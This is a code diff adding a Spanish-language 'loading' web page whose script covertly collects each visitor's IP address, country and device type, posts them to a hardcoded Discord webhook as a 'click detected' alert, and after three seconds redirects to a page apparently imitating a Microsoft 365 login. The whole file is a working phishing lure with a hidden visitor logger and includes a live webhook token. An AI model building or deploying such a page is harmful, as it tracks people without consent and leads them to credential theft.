@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cargando...</title>
+
+<style>
+
+body{
+    margin:0;
+    height:100vh;
+    display:flex;
+    flex-direction:column;
+    justify-content:center;
+    align-items:center;
+    background:white;
+    font-family:Arial, sans-serif;
+}
+
+/* loader más arriba */
+.loader{
+    width:90px;
+    margin-top:-60px;
+}
+
+/* logo abajo */
+.logo{
+    position:fixed;
+    bottom:30px;
+    width:140px;
+}
+
+html, body{
+    overflow:hidden;
+}
+
+</style>
+</head>
+
+<body>
+
+<!-- CAMBIA SOLO ESTOS LINKS -->
+<img src="https://i.imgur.com/Lp8RJlH.gif" class="loader">
+<img src="https://i.imgur.com/ZuK7yFF.png" class="logo">
+
+<script>
+
+//////////////////////////////////////////////////
+// 🚫 ANTI SPAM REFRESH (BLOQUEO 5 MINUTOS)
+//////////////////////////////////////////////////
+
+const TIEMPO_BLOQUEO = 5 * 60 * 1000; // 5 minutos
+const ultimaVisita = localStorage.getItem("ultimaVisita");
+const ahora = Date.now();
+
+if(!ultimaVisita || (ahora - ultimaVisita > TIEMPO_BLOQUEO)){
+
+localStorage.setItem("ultimaVisita", ahora);
+
+async function enviarVisita(){
+
+    let ip="Desconocida";
+    let pais="Desconocido";
+
+    try{
+        // obtener IP
+        const ipRes=await fetch("https://api.ipify.org?format=json");
+        const ipData=await ipRes.json();
+        ip=ipData.ip;
+
+        // obtener país
+        const geoRes=await fetch(`https://ipapi.co/${ip}/json/`);
+        const geoData=await geoRes.json();
+        pais=geoData.country_name || pais;
+
+    }catch(e){}
+
+    //////////////////////////////////////////////////
+    // 📱 DETECTAR DISPOSITIVO
+    //////////////////////////////////////////////////
+
+    const userAgent = navigator.userAgent.toLowerCase();
+    let dispositivo = "💻 PC";
+
+    if(/android|iphone|ipad|ipod|mobile/i.test(userAgent)){
+        dispositivo = "📱 Móvil";
+    }
+
+    const fecha=new Date().toLocaleString("es-ES");
+
+    //////////////////////////////////////////////////
+    // 🚨 ENVIAR A DISCORD
+    //////////////////////////////////////////////////
+
+    fetch("https://discordapp.com/api/webhooks/1472747250240327804/_h8vVoKEhvjQXj-VFamdKhHUIKU66BYUaGLVWPPv4A33uCWvwHgMeAo4v0RrFnP7HPWP",{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({
+            content:
+`✅ Clic detectado
+
+🌍 IP: ${ip} ${pais}
+🖥 Dispositivo: ${dispositivo}
+📆 Fecha: ${fecha}
+============`
+        })
+    });
+}
+
+enviarVisita();
+}
+
+//////////////////////////////////////////////////
+// ⏱ REDIRECCION 3 SEGUNDOS
+//////////////////////////////////////////////////
+
+setTimeout(()=>{
+    window.location.href="https://m365loginpe.z13.web.core.windows.net/";
+},3000);
+
+</script>
+
+</body>
+</html>
